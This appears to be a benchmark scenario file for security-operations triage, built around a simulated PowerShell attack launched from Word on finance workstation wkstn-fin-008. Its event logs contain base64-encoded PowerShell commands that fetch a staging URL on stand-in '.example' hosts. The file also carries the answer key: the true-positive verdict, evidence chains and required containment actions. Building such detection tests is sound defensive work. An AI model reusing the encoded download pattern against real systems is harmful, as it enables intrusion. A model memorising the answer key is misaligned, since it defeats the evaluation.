@@ -1,0 +1,228 @@
+id: v2_exec_script_a
+title: Encoded Script Interpreter Activity
+tactic_id: TA0002
+tactic_name: Execution
+technique_ids:
+- T1059.001
+pair_id: pair_v2_exec_script
+archetype: multi_hop
+difficulty: hard
+description: Encoded script interpreter launch correlated with external DNS lookup via DHCP lease resolution.
+log_sources:
+- crowdstrike_edr
+- zeek_dns
+noise_seed: 200201
+noise_event_count: 350
+baseline_handoff:
+  baseline_id: bl_01qf0pjzvj5pz85em7sjdq
+  baseline_name: Encoded Script Launch Frequency per Workstation
+  entity_type: host
+  entity_value: wkstn-fin-008
+  peer_group: finance-workstations
+  window_start: '2027-01-15T08:00:00Z'
+  window_end: '2027-01-15T10:00:00Z'
+  observed_count: 17
+  baseline_mean: 2.0
+  baseline_stddev: 2.4
+  z_score: 6.2
+  history_days: 45
+  novel_values:
+  - powershell.exe
+  - sync-edge.example
+  prevalence_pct: 1.1
+  watchlist_tags: []
+  prior_alerts_30d: 1
+  recent_suppressions:
+  - SUP-2027-0145
+  summary: ''
+hunt_brief:
+  hunt_id: HUNT-2027-0201
+  title: Encoded Script Interpreter Review
+  hypothesis: Correlate encoded script invocation on finance endpoints with external DNS lookups.
+  opening_query: ''
+  window_start: '2027-01-15T08:00:00Z'
+  window_end: '2027-01-15T10:00:00Z'
+  charter_notes: Validate encoded script interpreter invocations against signed endpoint binaries and approved deployment
+    records.
+  known_memory: []
+  pivot_summary: ''
+case_handoff:
+  case_id: CASE-2027-0201
+  title: Encoded Script Interpreter Invocation on wkstn-fin-008
+  rule_name: Encoded Script Interpreter Telemetry
+  initial_severity: high
+  entities:
+  - type: host
+    value: wkstn-fin-008
+  - type: user
+    value: r.patel
+  trigger_summary: Workstation wkstn-fin-008 launched powershell.exe with encoded arguments followed by external
+    DNS activity.
+  available_soar_actions:
+  - crowdstrike.contain_host
+  - okta.suspend_user
+  - akamai.block_ip
+  - aws.revoke_sessions
+  - case.add_tag
+  - case.preserve_evidence
+  edr_context:
+    sensor_id: aid_3e8617593d6f9082
+    os_version: Windows 11 Enterprise 24H2
+    sensor_online: true
+    quarantined: false
+    isolated: false
+    running_processes:
+    - WINWORD.EXE
+    - powershell.exe
+    binary_hashes:
+      WINWORD.EXE: 5efda80dfd381c18cc226c287dd37519cb929f4b8a3e37436395e967aec5694e
+      powershell.exe: 389c68935d478103fdbedbe24121bf24b89a4880c063579a2c478477e18aa96d
+    sensor_last_seen_utc: '2027-01-15T08:40:00Z'
+enrichment:
+  dhcp_leases:
+  - ip: 10.20.44.28
+    hostname: wkstn-fin-008
+    mac: 3c:22:fb:08:14:88
+    lease_start: '2027-01-15T07:00:00Z'
+    lease_end: '2027-01-15T09:00:00Z'
+    vlan: corp-workstations
+  - ip: 10.20.44.28
+    hostname: wkstn-ops-021
+    mac: 3c:22:fb:21:09:21
+    lease_start: '2027-01-15T09:05:00Z'
+    lease_end: '2027-01-15T13:00:00Z'
+    vlan: corp-workstations
+events:
+- id: evt_01pjwapwd52zk9cv53c745
+  time: 1800001143000
+  timestamp: '2027-01-15T08:19:03Z'
+  class_uid: 1007
+  category_uid: 1
+  activity_id: 1
+  status_id: 1
+  severity_id: 3
+  metadata.log_source: crowdstrike_edr
+  message: ProcessRollup2 host=wkstn-fin-008 user=r.patel proc=powershell.exe parent=WINWORD.EXE
+  device.hostname: wkstn-fin-008
+  actor.user.name: r.patel
+  process.name: powershell.exe
+  process.parent_process.name: WINWORD.EXE
+  process.cmd_line: powershell.exe -NoProfile -EncodedCommand SW52b2tlLVRlbGVtZXRyeUNoZWNrIC1VcmkgaHR0cHM6Ly91cGRhdGVzLTQ0LnN5bmMtZWRnZS5leGFtcGxlL3N0YWdlIC1Ub2tlbiBzeW4tOTg0MTI=
+  process.file.path: C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+  file.hashes.sha256: 389c68935d478103fdbedbe24121bf24b89a4880c063579a2c478477e18aa96d
+- id: evt_01334qx2kjmbyj4m0zm5zf
+  time: 1800001149000
+  timestamp: '2027-01-15T08:19:09Z'
+  class_uid: 4003
+  category_uid: 4
+  activity_id: 1
+  status_id: 1
+  severity_id: 2
+  metadata.log_source: zeek_dns
+  message: dns query=sync-edge.example src=10.20.44.28 qtype=A rcode=NOERROR
+  src_endpoint.ip: 10.20.44.28
+  dst_endpoint.ip: 10.10.0.10
+  dst_endpoint.port: 53
+  query.hostname: sync-edge.example
+  unmapped:
+    qtype_name: A
+    rcode_name: NOERROR
+    answers: 198.51.100.81
+- id: evt_01m8t6wzwdedqm7r9v5pj1
+  time: 1800001154000
+  timestamp: '2027-01-15T08:19:14Z'
+  class_uid: 1001
+  category_uid: 1
+  activity_id: 1
+  status_id: 1
+  severity_id: 3
+  metadata.log_source: crowdstrike_edr
+  message: FileWrite host=wkstn-fin-008 user=r.patel proc=powershell.exe file=C:\Users\r.patel\AppData\Local\Temp\stage-init.tmp
+  device.hostname: wkstn-fin-008
+  actor.user.name: r.patel
+  process.name: powershell.exe
+  file.name: stage-init.tmp
+  file.path: C:\Users\r.patel\AppData\Local\Temp\stage-init.tmp
+- id: evt_01tjehvr259r2yfckx4hx4
+  time: 1800001162000
+  timestamp: '2027-01-15T08:19:22Z'
+  class_uid: 4003
+  category_uid: 4
+  activity_id: 1
+  status_id: 1
+  severity_id: 2
+  metadata.log_source: zeek_dns
+  message: dns query=cfg.sync-edge.example src=10.20.44.28 qtype=A rcode=NOERROR
+  src_endpoint.ip: 10.20.44.28
+  dst_endpoint.ip: 10.10.0.10
+  dst_endpoint.port: 53
+  query.hostname: cfg.sync-edge.example
+  unmapped:
+    qtype_name: A
+    rcode_name: NOERROR
+    answers: 198.51.100.81
+ground_truth:
+  label: true_positive
+  expected_baseline_decision: escalate
+  expected_hunt_verdict: escalated
+  expected_case_disposition: true_positive
+  expected_tactic_id: TA0002
+  expected_technique_ids:
+  - T1059.001
+  primary_entity: wkstn-fin-008
+  patient_zero_entity: wkstn-fin-008
+  accepted_entity_aliases:
+  - 10.20.44.28
+  affected_entities:
+  - wkstn-fin-008
+  - r.patel
+  extracted_artifacts:
+  - https://updates-44.sync-edge.example/stage
+  - syn-98412
+  - 198.51.100.81
+  required_evidence_ids:
+  - evt_01pjwapwd52zk9cv53c745
+  - evt_01334qx2kjmbyj4m0zm5zf
+  - evt_01m8t6wzwdedqm7r9v5pj1
+  - evt_01tjehvr259r2yfckx4hx4
+  required_evidence_chains:
+  - - evt_01pjwapwd52zk9cv53c745
+  - - evt_01334qx2kjmbyj4m0zm5zf
+    - evt_01tjehvr259r2yfckx4hx4
+  - - evt_01m8t6wzwdedqm7r9v5pj1
+  allow_destructive_soar: true
+  required_soar_actions:
+  - action: crowdstrike.contain_host
+    target: wkstn-fin-008
+    requires_approval: true
+  - action: akamai.block_ip
+    target: 198.51.100.81
+    requires_approval: true
+  forbidden_soar_targets:
+  - dc-prod-01
+  - dc-prod-02
+  - core-payment-db-01
+  rationale: An office application spawned an encoded script interpreter on wkstn-fin-008 followed by temp staging
+    and external DNS lookups on its active DHCP lease.
+detection_replay:
+  target_event_ids:
+  - evt_01pjwapwd52zk9cv53c745
+  mutated_attack_events:
+  - id: evt_011zywfmkms3kmv0kc2py1
+    time: 1802701323000
+    timestamp: '2027-02-15T14:22:03Z'
+    class_uid: 1007
+    category_uid: 1
+    activity_id: 1
+    status_id: 1
+    severity_id: 3
+    metadata.log_source: crowdstrike_edr
+    message: ProcessRollup2 host=wkstn-hr-042 user=m.chen proc=powershell.exe parent=WINWORD.EXE
+    device.hostname: wkstn-hr-042
+    actor.user.name: m.chen
+    process.name: powershell.exe
+    process.parent_process.name: WINWORD.EXE
+    process.cmd_line: powershell.exe -NoProfile -EncodedCommand SW52b2tlLVRlbGVtZXRyeUNoZWNrIC1VcmkgaHR0cHM6Ly9jZG4tc3RhZ2UtNzcucmVsYXktY2hlY2suZXhhbXBsZS9pbml0IC1Ub2tlbiBzeW4tNDQxMDk=
+    process.file.path: C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+    file.hashes.sha256: 389c68935d478103fdbedbe24121bf24b89a4880c063579a2c478477e18aa96d
+  held_out_benign_events: []
